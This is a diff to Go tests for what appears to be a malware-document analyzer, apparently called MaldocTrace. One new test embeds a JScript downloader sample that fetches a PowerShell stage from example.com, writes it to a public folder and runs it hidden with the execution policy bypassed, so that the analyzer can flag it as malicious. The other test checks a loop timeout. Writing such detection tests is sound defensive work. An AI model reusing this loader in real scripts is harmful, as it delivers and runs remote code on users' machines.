@@ -7,6 +7,7 @@ import (
 	"encoding/base64"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/debugactiveprocess/MaldocTrace/report"
 	"github.com/debugactiveprocess/MaldocTrace/vba/runtime"
@@ -483,5 +484,70 @@ func TestScriptFileDetection(t *testing.T) {
 		if got := detectScriptRun(c.name, c.text) != nil; got != c.want {
 			t.Errorf("detectScriptRun(%s, %.30q) = %v, want %v", c.name, c.text, got, c.want)
 		}
+	}
+}
+
+// A loader that tests the downloaded text before writing and running it
+// goes on: the response is not fetched, but it is not empty either.
+func TestJScriptDownloadedTextIsNotEmpty(t *testing.T) {
+	src := `function get(url) {
+    var http = new ActiveXObject("MSXML2.XMLHTTP");
+    http.open("GET", url, false);
+    http.send();
+    return http.status === 200 ? http.responseText : null;
+}
+var text = get("http://example.com/stage.ps1");
+if (text) {
+    var fso = new ActiveXObject("Scripting.FileSystemObject");
+    var path = "C:\\Users\\Public\\stage.ps1";
+    var f = fso.CreateTextFile(path, true);
+    f.Write(text);
+    f.Close();
+    new ActiveXObject("WScript.Shell").Run('powershell.exe -ExecutionPolicy Bypass -file "' + path + '"', 0, true);
+}
+`
+	r := jsReport(t, "loader.js", src)
+	if !hasCommand(r, `-file "C:\Users\Public\stage.ps1"`) {
+		t.Fatalf("commands %v diags %+v", allCommands(r), r.Diagnostics)
+	}
+	if r.Verdict != "malicious" {
+		t.Errorf("verdict = %s: %v", r.Verdict, r.VerdictReasons)
+	}
+}
+
+// A script written for another JavaScript host, whose decoder needs an
+// object JScript does not have and whose loop catches the error and tries
+// again, stops at once instead of running until the time limit.
+func TestJScriptLoopOnMissingHostObject(t *testing.T) {
+	src := `var list = ["a", "b", "c"];
+function decode(s) { return new TextDecoder().decode(new Uint8Array([1, 2])); }
+while (true) {
+    try {
+        if (decode(list[0]) === "x") break;
+        list.push(list.shift());
+    } catch (e) {
+        list.push(list.shift());
+    }
+}
+`
+	start := time.Now()
+	r := jsReport(t, "other-host.js", src)
+	if d := time.Since(start); d > 20*time.Second {
+		t.Errorf("took %s", d)
+	}
+	if r.Status != "partial" {
+		t.Errorf("status = %s", r.Status)
+	}
+	found := false
+	for _, d := range r.Diagnostics {
+		if strings.Contains(d.Message, "targets another JavaScript host") {
+			found = true
+		}
+	}
+	if !found {
+		t.Errorf("no diagnostic: %+v", r.Diagnostics)
+	}
+	if r.Verdict == "clean" {
+		t.Errorf("a script that could not run is not clean: %v", r.VerdictReasons)
 	}
 }
